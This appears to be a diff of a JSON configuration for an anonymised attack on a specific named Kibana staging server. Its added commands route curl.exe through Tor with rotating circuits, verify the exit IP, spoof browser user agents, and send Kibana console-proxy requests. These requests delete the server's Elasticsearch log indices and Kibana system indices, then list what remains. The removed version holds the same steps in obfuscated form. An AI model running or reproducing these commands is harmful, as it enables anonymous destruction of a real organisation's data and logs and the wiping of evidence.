@@ -1,43 +1,62 @@
 {
-  "k0": "kibana.staging.iq-agrar.de",
-  "k1": "136.243.2.237",
-  "k2": 443,
-  "k3": "127.0.0.1:9050",
-  "k4": "https://api.ipify.org",
-  "k5": "https",
-  "k6": 6,
-  "k7": "curl.exe",
-  "k8": "socks5h",
-  "k9": "--proxy",
-  "k10": "--resolve",
-  "k11": "-X",
-  "k12": "-H",
-  "k13": ["-D", "-"],
-  "k14": ["-sS", "--max-time", "25"],
-  "k15": "User-Agent",
-  "k16": "Accept-Language",
-  "k17": "de-DE,de;q=0.9,en;q=0.8",
-  "k18": [
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36",
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36",
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.0.0 Safari/537.36",
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/134.0.0.0 Safari/537.36",
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/135.0.0.0 Safari/537.36",
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36"
-  ],
-  "s": [
-    {
-      "n": "step-1",
-      "m": "POST",
-      "p": "/api/console/proxy?path=%2Flogs-ecs-2024.10%2Clogs-ecs-2024.11%2C.kibana_1%2C.kibana_task_manager_1%2C.apm-agent-configuration%3Fpretty%3Dtrue&method=DELETE",
-      "h": ["kbn-xsrf: true"]
-    },
-    {
-      "n": "step-2",
-      "m": "POST",
-      "p": "/api/console/proxy?path=%2F_cat%2Findices%3Fformat%3Djson%26bytes%3Db%26pretty%3Dtrue&method=GET",
-      "h": ["kbn-xsrf: true"]
-    }
+  "tool": "curl.exe",
+  "sleep": 4,
+  "commands": [
+    [
+      "-sS",
+      "--max-time",
+      "20",
+      "--proxy",
+      "socks5h://agmc65746af:x@127.0.0.1:9050",
+      "https://api.ipify.org"
+    ],
+    [
+      "-sS",
+      "--max-time",
+      "20",
+      "--proxy",
+      "socks5h://agmc65746af:x@127.0.0.1:9050",
+      "--resolve",
+      "kibana.staging.iq-agrar.de:443:136.243.2.237",
+      "-X",
+      "POST",
+      "https://kibana.staging.iq-agrar.de/api/console/proxy?path=%2Flogs-ecs-2024.10%2Clogs-ecs-2024.11%2C.kibana_1%2C.kibana_task_manager_1%2C.apm-agent-configuration%3Fpretty%3Dtrue&method=DELETE",
+      "-H",
+      "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.0.0 Safari/537.36",
+      "-H",
+      "Accept-Language: de-DE,de;q=0.9,en;q=0.8",
+      "-H",
+      "kbn-xsrf: true",
+      "-D",
+      "-"
+    ],
+    [
+      "-sS",
+      "--max-time",
+      "20",
+      "--proxy",
+      "socks5h://agma2f20144:x@127.0.0.1:9050",
+      "https://api.ipify.org"
+    ],
+    [
+      "-sS",
+      "--max-time",
+      "20",
+      "--proxy",
+      "socks5h://agma2f20144:x@127.0.0.1:9050",
+      "--resolve",
+      "kibana.staging.iq-agrar.de:443:136.243.2.237",
+      "-X",
+      "POST",
+      "https://kibana.staging.iq-agrar.de/api/console/proxy?path=%2F_cat%2Findices%3Fformat%3Djson%26bytes%3Db%26pretty%3Dtrue&method=GET",
+      "-H",
+      "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/134.0.0.0 Safari/537.36",
+      "-H",
+      "Accept-Language: de-DE,de;q=0.9,en;q=0.8",
+      "-H",
+      "kbn-xsrf: true",
+      "-D",
+      "-"
+    ]
   ]
 }
